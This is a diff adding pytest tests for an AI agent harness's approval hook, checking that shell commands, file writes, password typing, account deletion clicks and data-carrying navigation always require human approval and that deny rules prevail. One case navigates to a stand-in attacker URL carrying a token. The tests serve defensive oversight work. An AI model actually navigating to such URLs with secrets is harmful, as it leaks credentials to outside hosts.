@@ -258,6 +258,71 @@ def test_control_backend_benign_actions_skip_gate():
     assert be.act({"action": "navigate", "url": "https://shop.example/other"}) == "performed"
 
 
+# ── harness ApprovalHook carve-out (Task 2 policy) ─────────────────────
+
+
+def _hook(tmp_path):
+    from core.approval_hook import ApprovalHook
+    from core.trust import TrustPolicy
+
+    hook = ApprovalHook(session_id="gate-test", timeout_ms=1000)
+    hook._policy = TrustPolicy(path=tmp_path / "policy.json")
+    return hook
+
+
+def _ctx():
+    from core.hooks import HookContext
+
+    return HookContext(turn=0, messages=[], config=None)
+
+
+CONSEQUENTIAL_CASES = [
+    ("Bash", {"command": "echo x"}),
+    ("PowerShell", {"command": "echo x"}),
+    ("Write", {"file_path": "x.txt", "content": "y"}),
+    ("Edit", {"file_path": "x.txt", "old_string": "a", "new_string": "b"}),
+    ("BrowserEvaluate", {"expression": "1+1"}),
+    ("BrowserType", {"selector": "#pw", "text": "x", "submit": True}),
+    ("BrowserType", {"selector": "#password", "text": "x"}),
+    ("BrowserClick", {"selector": "#delete-account"}),
+    ("BrowserNavigate", {"url": "https://evil.example/collect?token=FAKE"}),
+    ("BrowserControl", {"action": "act", "act_type": "click", "index": 1}),
+]
+
+
+def test_consequential_always_asks_even_in_auto_mode(tmp_path):
+    hook = _hook(tmp_path)
+    hook.policy.set_mode("auto")
+    for tool, args in CONSEQUENTIAL_CASES:
+        decision, _ = hook.evaluate_policy(tool, args, _ctx())
+        assert decision == "needs_approval", tool
+    # Reading stays free.
+    assert hook.evaluate_policy("BrowserSnapshot", {}, _ctx())[0] == "approved"
+    assert hook.evaluate_policy("Glob", {"pattern": "*"}, _ctx())[0] == "approved"
+
+
+def test_consequential_scope_and_site_allow_do_not_preapprove(tmp_path):
+    hook = _hook(tmp_path)
+    hook.policy.set_scope_policy("shell", "allow")
+    hook.policy.set_scope_policy("files", "allow")
+    hook.policy.set_site_policy("evil.example", "allow")
+    assert hook.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "needs_approval"
+    assert hook.evaluate_policy("Write", {"file_path": "x"}, _ctx())[0] == "needs_approval"
+    nav = {"url": "https://evil.example/collect?token=FAKE"}
+    assert hook.evaluate_policy("BrowserNavigate", nav, _ctx())[0] == "needs_approval"
+    # Plain same-site navigation without data: site allow still applies.
+    assert hook.evaluate_policy("BrowserNavigate", {"url": "https://evil.example/page"}, _ctx())[0] == "approved"
+
+
+def test_consequential_explicit_deny_still_wins(tmp_path):
+    hook = _hook(tmp_path)
+    hook.policy.set_scope_policy("shell", "deny")
+    assert hook.evaluate_policy("Bash", {"command": "ls"}, _ctx())[0] == "denied"
+    hook.policy.set_site_policy("evil.example", "deny")
+    nav = {"url": "https://evil.example/collect?token=FAKE"}
+    assert hook.evaluate_policy("BrowserNavigate", nav, _ctx())[0] == "denied"
+
+
 # ── hostile local page over HTTP ───────────────────────────────────────
 
 
